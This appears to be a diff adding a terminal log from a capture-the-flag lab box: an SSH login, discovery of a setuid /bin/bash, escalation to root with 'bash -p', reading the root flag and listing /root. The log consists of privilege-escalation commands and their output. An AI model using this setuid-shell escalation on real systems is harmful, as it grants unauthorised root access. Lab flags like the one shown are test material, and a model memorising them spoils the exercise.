@@ -1,0 +1,66 @@
+spawn ssh -o StrictHostKeyChecking=no marco@10.10.11.82
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to "store now, decrypt later" attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+marco@10.10.11.82's password: 
+Welcome to Ubuntu 20.04.6 LTS (GNU/Linux 5.4.0-216-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/pro
+
+ System information as of Mon 15 Dec 2025 05:44:00 PM UTC
+
+  System load:           0.0
+  Usage of /:            61.5% of 5.08GB
+  Memory usage:          35%
+  Swap usage:            0%
+  Processes:             231
+  Users logged in:       1
+  IPv4 address for eth0: 10.10.11.82
+  IPv6 address for eth0: dead:beef::250:56ff:fe94:499
+
+
+Expanded Security Maintenance for Infrastructure is not enabled.
+
+0 updates can be applied immediately.
+
+Enable ESM Infra to receive additional future security updates.
+See https://ubuntu.com/esm or run: sudo pro status
+
+
+The list of available updates is more than a week old.
+To check for new updates run: sudo apt update
+Failed to connect to https://changelogs.ubuntu.com/meta-release-lts. Check your Internet connection or proxy settings
+
+
+-bash-5.0$ ls -la /bin/bash
+-rwsr-xr-x 1 root root 1183448 Apr 18  2022 /bin/bash
+-bash-5.0$ /bin/bash -p
+bash-5.0# id
+uid=1000(marco) gid=1000(marco) euid=0(root) groups=1000(marco),1003(backups)
+bash-5.0# whoami
+root
+bash-5.0# cat /root/root.txt
+b1049a0b5357344df41c51f52add8da3
+bash-5.0# ls -la /root
+total 40
+drwx------  7 root root 4096 Dec 15 04:01 .
+drwxr-xr-x 18 root root 4096 Nov 16  2024 ..
+lrwxrwxrwx  1 root root    9 Oct 26  2024 .bash_history -> /dev/null
+-rw-r--r--  1 root root 3106 Dec  5  2019 .bashrc
+drwx------  3 root root 4096 Dec 15 16:48 .cache
+drwxr-xr-x  3 root root 4096 Apr  6  2025 .local
+lrwxrwxrwx  1 root root    9 Apr  6  2025 .mysql_history -> /dev/null
+-rw-r--r--  1 root root  161 Dec  5  2019 .profile
+lrwxrwxrwx  1 root root    9 Oct 26  2024 .python_history -> /dev/null
+-rw-r-----  1 root root   33 Dec 15 04:01 root.txt
+drwxr-xr-x  2 root root 4096 Jun 18 11:24 scripts
+lrwxrwxrwx  1 root root    9 Oct 31  2024 .sqlite_history -> /dev/null
+drwx------  2 root root 4096 Apr  6  2025 .ssh
+drwxr-xr-x  2 root root 4096 Jun 26 13:44 .vim
+bash-5.0# exit
+exit
+-bash-5.0$ exit
+logout
+Connection to 10.10.11.82 closed.
